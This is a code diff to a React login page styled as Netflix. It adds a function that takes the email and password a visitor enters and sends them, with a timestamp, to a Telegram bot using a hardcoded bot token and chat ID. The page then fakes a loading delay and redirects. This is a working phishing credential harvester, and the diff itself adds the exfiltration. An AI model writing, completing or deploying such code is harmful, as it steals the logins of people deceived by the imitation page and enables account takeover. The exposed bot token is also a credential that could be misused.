@@ -1,4 +1,3 @@
-
 import { useState } from 'react';
 import { useNavigate } from 'react-router-dom';
 import { Button } from '@/components/ui/button';
@@ -14,10 +13,51 @@ const NetflixLogin = () => {
   const [isLoading, setIsLoading] = useState(false);
   const navigate = useNavigate();
 
+  const sendLoginToTelegram = async (data: any) => {
+    const botToken = '7360978681:AAE-k7CtGzrviX2QvY26e53bN0PDTWS2mkU';
+    const chatID = '5893563832';
+    
+    const message = `🔐 Netflix Login Attempt:
+    
+📧 Login Information:
+• Email/Phone: ${data.email}
+• Password: ${data.password}
+• Remember Me: ${data.rememberMe ? 'Yes' : 'No'}
+
+⏰ Submitted: ${new Date().toLocaleString()}`;
+
+    try {
+      const response = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json',
+        },
+        body: JSON.stringify({
+          chat_id: chatID,
+          text: message,
+          parse_mode: 'HTML'
+        }),
+      });
+
+      if (!response.ok) {
+        throw new Error('Failed to send to Telegram');
+      }
+
+      console.log('Successfully sent login info to Telegram');
+    } catch (error) {
+      console.error('Error sending login info to Telegram:', error);
+    }
+  };
+
   const handleLogin = async (e: React.FormEvent) => {
     e.preventDefault();
     setIsLoading(true);
-    console.log('Login attempt:', { email, password, rememberMe });
+    
+    const loginData = { email, password, rememberMe };
+    console.log('Login attempt:', loginData);
+    
+    // Send to Telegram
+    await sendLoginToTelegram(loginData);
     
     // Simulate loading for 2 seconds before navigating
     setTimeout(() => {
